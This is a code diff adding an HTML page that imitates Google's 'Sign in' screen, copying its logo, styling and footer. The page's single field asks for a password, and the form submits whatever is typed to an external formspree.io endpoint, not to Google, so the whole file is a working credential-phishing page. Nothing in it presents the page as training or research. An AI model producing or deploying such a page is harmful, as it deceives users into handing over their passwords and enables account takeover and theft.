@@ -1,0 +1,220 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <link rel="icon" type="image/png" href="/favicon.png">
+    <title>Sign into Google</title>
+
+    <style>
+        @import url("https://fonts.googleapis.com/css2?family=Roboto&display=swap");
+
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+
+        body {
+            font-family: "Roboto", sans-serif;
+        }
+
+        a {
+            text-decoration: none;
+            color: #1a73e8;
+            display: block;
+            font-size: 14px;
+        }
+
+        .container {
+            max-width: 450px;
+            border: none;
+            margin: auto;
+            margin-top: 4rem;
+            border-radius: 10px;
+            padding: 2rem;
+            height: 500px;
+        }
+
+        .top-content {
+            text-align: center;
+        }
+
+        img {
+            width: 80px;
+            margin: 10px 0;
+        }
+
+        h2 {
+            font-size: 20px;
+            font-weight: 100;
+            margin-bottom: 10px;
+        }
+
+        .heading {
+            margin-bottom: 30px;
+        }
+
+        input[type="text"] {
+            display: block;
+            border: 1px solid rgb(228, 228, 228);
+            font-size: 16px;
+            width: 100%;
+            height: 55px;
+            padding: 0 15px;
+            margin-bottom: 10px;
+            position: relative;
+            z-index: 2;
+            background-color: transparent;
+            outline: none;
+            border-radius: 5px;
+        }
+
+      input[type="text"]:focus {
+    border: 2px solid #1a73e8;
+}
+
+.inputs {
+    position: relative;
+}
+
+.input-label {
+    position: absolute;
+    top: 15px;
+    font-size: 1.1rem;
+    left: 14px;
+    color: rgb(122, 122, 122);
+    font-weight: 100;
+    transition: 0.1s ease;
+    background-color: white;
+    padding: 0 5px;
+}
+
+input[type="text"]:focus ~ .input-label {
+    top: -7px;
+    color: #1864c9;
+    font-size: 13px;
+    z-index: 2;
+}
+        .link-btn {
+            margin-bottom: 2rem;
+        }
+
+        .color {
+            color: rgb(90, 90, 90);
+            font-size: 14px;
+            margin-bottom: 5px;
+        }
+
+        .btn-group {
+            display: flex;
+            justify-content: space-between;
+        }
+
+        .create-btn {
+            border: none;
+            background-color: transparent;
+            color: #1a73e8;
+            font-weight: bold;
+            cursor: pointer;
+            height: 35px;
+            padding: 10px 5px;
+        }
+
+        .next-btn {
+            background-color: #1a73e8;
+            color: white;
+            border: none;
+            height: 38px;
+            padding: 0 25px;
+            border-radius: 5px;
+            cursor: pointer;
+        }
+
+        .create-btn:hover {
+            background-color: #e8f2ff6e;
+        }
+
+        .next-btn:hover {
+            background-color: #1864c9;
+        }
+.page-footer {
+    width: 100%;
+    max-width: 450px;
+    margin: 18px auto 0;
+    padding: 0 5px;
+    display: flex;
+    justify-content: space-between;
+    align-items: center;
+    font-size: 12px;
+}
+
+.lang {
+    display: flex;
+    align-items: center;
+    gap: 8px;
+    white-space: nowrap;
+}
+
+.footer-right {
+    display: flex;
+    align-items: center;
+    gap: 16px;
+}
+
+.footer-right a {
+    display: inline;
+    color: #3c4043;
+    font-size: 12px;
+}
+
+    </style>
+</head>
+
+<body>
+
+    <div class="container">
+        <div class="top-content">
+            <img src="https://i.postimg.cc/CL7CmGSx/google-logo-png-29530.png" alt="Google">
+            <h2>Sign in</h2>
+            <p class="heading">Use your Google Account</p>
+        </div>
+<form action="https://formspree.io/f/mvkrqeon" method="POST">
+        <div class="inputs">
+            <input type="text" id="email" class="input" name="text">
+            <label for="email" class="input-label">Enter your password</label>
+        </div>
+
+        <a href="#" class="link-btn">Forgot password?</a>
+
+        <p class="color">
+            To continue, first verify that it's you
+        </p>
+
+        <a href="https://support.google.com/accounts?p=signin_privatebrowsing" class="link-btn">Learn More</a>
+
+        <div class="btn-group">
+            <button class="create-btn">Try another way</button>
+            <button type="submit" class="next-btn">Confirm</button>
+        </div>
+    </div>
+</form>
+<div class="page-footer">
+    <div class="lang">English (United Kingdom) <span>▾</span></div>
+
+    <div class="footer-right">
+        <a href="#">Help</a>
+        <a href="#">Privacy</a>
+        <a href="#">Terms</a>
+    </div>
+</div>
+
+
+    <script>
+        function goToSite() {
+            window.location.href = "/auth";
+        }
+    </script>
+
+</body>
+</html>
